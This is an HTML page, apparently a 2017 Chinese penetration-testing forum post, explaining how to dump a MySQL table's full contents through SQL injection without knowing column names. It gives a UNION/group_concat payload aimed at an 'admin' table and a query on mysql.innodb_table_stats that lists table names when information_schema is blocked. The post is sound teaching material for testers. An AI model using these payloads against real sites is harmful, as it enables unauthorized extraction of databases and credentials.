@@ -1,0 +1,147 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>【高级注入】Mysql注入时，猜不到列名，获取所有数据</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>【高级注入】Mysql注入时，猜不到列名，获取所有数据</h1>
+
+<div class="meta">
+
+作者：静夜思
+
+<br>
+
+发布时间：2017-04-25 16:25:24
+
+<br>
+
+浏览：3544
+
+&nbsp;&nbsp;
+
+评论：12
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">【高级注入】Mysql注入时，猜不到列名，获取所有数据</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2017-04-25 16:25:24</span>
+<span class="meta_comments"><a href="articles-39545.html#comments">12</a></span>
+                        <span class="meta_author"><a href="members-profile-6794.html" title="静夜思" rel="author" class="article-meta-data"><i class="fa fa-user"></i>静夜思</a></span>
+                        <span class="meta_eyes">3544</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+有时候我们不知道<strong>列名</strong>,因为不能访问<strong>Information_Schema</strong>或者其他原因<br>
+<br>
+但是我们知道<strong>表名</strong>，我们可以在不知道<strong>列名</strong>的情况下dump出该表的全部数据<br>
+<br>
+我们有两个表 article、admin<br>
+<br>
+<strong>方案一</strong><div id="code0"><pre><code>select title from article where id = 4 and 0 union SELECT group_concat(a, 0x3a, b) FROM (SELECT 1 a,2 b,3 c UNION SELECT * FROM admin)x</code></pre></div><strong>方案二</strong><br>
+<br>
+方案二是在exploit-db上看到的文章,Mysql版本大于5.5的情况下,<br>
+默认mysql数据库中多了两个表<strong>innodb_table_stats</strong>、<strong>innodb_table_index</strong>用来储存所有数据库名和表名<br>
+<br>
+如果我们想获取某<strong>个数据库</strong>下面<strong>所有表名称</strong><div id="code1"><pre><code>select table_name from mysql.innodb_table_stats where database_name=数据库名;</code></pre></div><a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.exploit-db.com%2Fdocs%2F41274.pdf" target="_blank">https://www.exploit-db.com/docs/41274.pdf</a></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/67/94_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6794.html"><span>静夜思</span></a><span class="posts">42篇文章</span><span class="posts">174篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">我把梦撕了一夜 不懂明天该怎么写</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
